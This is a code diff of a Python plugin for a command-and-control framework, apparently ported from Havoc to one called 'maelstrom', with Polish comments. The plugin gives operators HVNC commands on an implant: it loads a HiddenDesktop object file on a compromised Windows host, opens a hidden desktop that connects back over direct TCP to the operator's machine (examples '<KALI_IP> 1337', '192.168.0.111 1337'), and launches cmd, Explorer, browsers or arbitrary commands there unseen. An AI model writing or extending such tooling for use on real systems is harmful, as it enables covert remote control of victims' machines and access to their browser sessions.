@@ -1,15 +1,18 @@
-# havoc-hiddendesktop — Havoc loader. Havoc PyRun_SimpleString has no __file__.
-from havoc import Demon, RegisterCommand
+# hiddendesktop — loader Maelstrom. PyRun_SimpleString nie ma __file__.
+# Import to moduł maelstrom (nie nazwa havoc). BOF na dysku nadal
+# HiddenDesktop.x64.o — tak nazywa go Makefile.
+from maelstrom import Demon, RegisterCommand, RegisterModule, Packer
 import os
 import random
 
-# Override: export HAVOC_HD_BIN=/path/to/bin  or edit HD_BIN.
-HD_BIN = os.environ.get("HAVOC_HD_BIN", "")
+# Override: export HD_BIN=/path/to/bin
+HD_BIN = os.environ.get("HD_BIN", "")
 HERE = ""
 for _p in (
     HD_BIN,
+    os.path.expanduser("~/github/hiddendesktop/bin"),
     os.path.expanduser("~/github/havoc-hiddendesktop/bin"),
-    os.path.expanduser("~/tools/havoc-hiddendesktop/bin"),
+    os.path.expanduser("~/tools/hiddendesktop/bin"),
     os.path.expanduser("~/tools/HiddenDesktop/bin"),
 ):
     if _p and os.path.isfile(os.path.join(_p, "HiddenDesktop.x64.o")):
@@ -43,7 +46,7 @@ def hidden_desktop(demonID, *param):
     demon = Demon(demonID)
     args = list(param)
     if len(args) < 2:
-        demon.ConsoleWrite(demon.CONSOLE_ERROR, "Usage: HiddenDesktop <server> <port> [desktop] [pipe]")
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "Usage: hiddendesktop <server> <port> [desktop] [pipe]")
         return False
     server = args[0]
     try:
@@ -63,10 +66,10 @@ def hidden_desktop(demonID, *param):
         demon.ConsoleWrite(demon.CONSOLE_ERROR, "missing BOF %s" % obj)
         return False
 
-    # Direct TCP to operator HVNC Server. Do not use Havoc rportfwd (not a bidirectional stream).
+    # Bezpośredni TCP do okna operatora. rportfwd teamservera nie jest strumieniem w obie strony.
     TaskID = demon.ConsoleWrite(
         demon.CONSOLE_TASK,
-        "HiddenDesktop desktop=%s pipe=%s pid=%d  connect %s:%d (direct)" % (desk, pipe, pid, server, port),
+        "hiddendesktop desktop=%s pipe=%s pid=%d  connect %s:%d (direct)" % (desk, pipe, pid, server, port),
     )
 
     packer = Packer()
@@ -84,7 +87,7 @@ def _launch(demonID, app, extra=None):
     demon = Demon(demonID)
     desk = _DESKTOP.get(demonID)
     if not desk:
-        demon.ConsoleWrite(demon.CONSOLE_ERROR, "no desktop — run HiddenDesktop first")
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "no desktop — run hiddendesktop first")
         return False
     obj = os.path.join(HERE, "%s.%s.o" % (app, demon.ProcessArch))
     if extra is not None:
@@ -129,16 +132,49 @@ def hd_firefox(demonID, *param):
 
 def hd_launch(demonID, *param):
     if not param:
-        Demon(demonID).ConsoleWrite(Demon(demonID).CONSOLE_ERROR, "Usage: hd-launch <command> [args]")
+        Demon(demonID).ConsoleWrite(Demon(demonID).CONSOLE_ERROR, "Usage: hiddendesktop launch <command> [args]")
         return False
     return _launch(demonID, "generic", extra=" ".join(param))
 
 
-RegisterCommand(hidden_desktop, "", "HiddenDesktop", "HVNC hidden desktop (direct TCP to operator). Usage: HiddenDesktop <KALI_IP> 1337", 0, "<server> <port> [desktop] [pipe]", "192.168.0.111 1337")
-RegisterCommand(hd_explorer, "", "hd-launch-explorer", "Explorer on hidden desktop", 0, "", "")
-RegisterCommand(hd_cmd, "", "hd-launch-cmd", "cmd on hidden desktop", 0, "", "")
-RegisterCommand(hd_run, "", "hd-launch-run", "Run dialog on hidden desktop", 0, "", "")
-RegisterCommand(hd_chrome, "", "hd-launch-chrome", "Chrome on hidden desktop", 0, "", "")
-RegisterCommand(hd_edge, "", "hd-launch-edge", "Edge on hidden desktop", 0, "", "")
-RegisterCommand(hd_firefox, "", "hd-launch-firefox", "Firefox on hidden desktop (-no-remote, empty profile)", 0, "", "")
-RegisterCommand(hd_launch, "", "hd-launch", "Run command on hidden desktop", 0, "<command> [args]", "notepad")
+def hd_help(demonID, *param):
+    # Samo `hiddendesktop` w C++ dokleja sub "help" (ConsoleInput, pętla modułu).
+    # Bez tego suba gołe polecenie wpada w start i traktuje "help" jak adres.
+    demon = Demon(demonID)
+    demon.ConsoleWrite(
+        demon.CONSOLE_INFO,
+        "\n".join(
+            [
+                "hiddendesktop <server> <port> [desktop] [pipe]",
+                "hiddendesktop start <server> <port> [desktop] [pipe]",
+                "hiddendesktop explorer | cmd | run | chrome | edge | firefox",
+                "hiddendesktop launch <command> [args]",
+            ]
+        ),
+    )
+    return True
+
+
+# Drugi argument RegisterCommand to kolumna modułu.
+# Pusty string = osobna linia Type=Command w głównym help (stąd siedem hd-launch*).
+# "hiddendesktop" = główny help ma jeden wiersz Module, subs tylko po `help hiddendesktop`.
+# Dispatcher: `hiddendesktop cmd` → argv[0] moduł, argv[1] sub, reszta do funkcji.
+# Start bez sub zostaje na pustym module, więc `hiddendesktop <ip> <port>` działa jak wcześniej.
+RegisterModule(
+    "hiddendesktop",
+    "Hidden desktop. hiddendesktop <ip> <port>, potem subs. help hiddendesktop",
+    "",
+    "start <server> <port> | explorer | cmd | run | chrome | edge | firefox | launch <command>",
+    "hiddendesktop cmd",
+    "",
+)
+RegisterCommand(hidden_desktop, "", "hiddendesktop", "Hidden desktop, direct TCP. Subs: help hiddendesktop", 0, "<server> <port> [desktop] [pipe]", "192.168.0.111 1337")
+RegisterCommand(hidden_desktop, "hiddendesktop", "start", "Open desktop, direct TCP to operator", 0, "<server> <port> [desktop] [pipe]", "192.168.0.111 1337")
+RegisterCommand(hd_explorer, "hiddendesktop", "explorer", "Explorer on hidden desktop", 0, "", "")
+RegisterCommand(hd_cmd, "hiddendesktop", "cmd", "cmd on hidden desktop", 0, "", "")
+RegisterCommand(hd_run, "hiddendesktop", "run", "Run dialog on hidden desktop", 0, "", "")
+RegisterCommand(hd_chrome, "hiddendesktop", "chrome", "Chrome on hidden desktop", 0, "", "")
+RegisterCommand(hd_edge, "hiddendesktop", "edge", "Edge on hidden desktop", 0, "", "")
+RegisterCommand(hd_firefox, "hiddendesktop", "firefox", "Firefox on hidden desktop (-no-remote, empty profile)", 0, "", "")
+RegisterCommand(hd_launch, "hiddendesktop", "launch", "Run command on hidden desktop", 0, "<command> [args]", "notepad")
+RegisterCommand(hd_help, "hiddendesktop", "help", "List subs", 0, "", "")
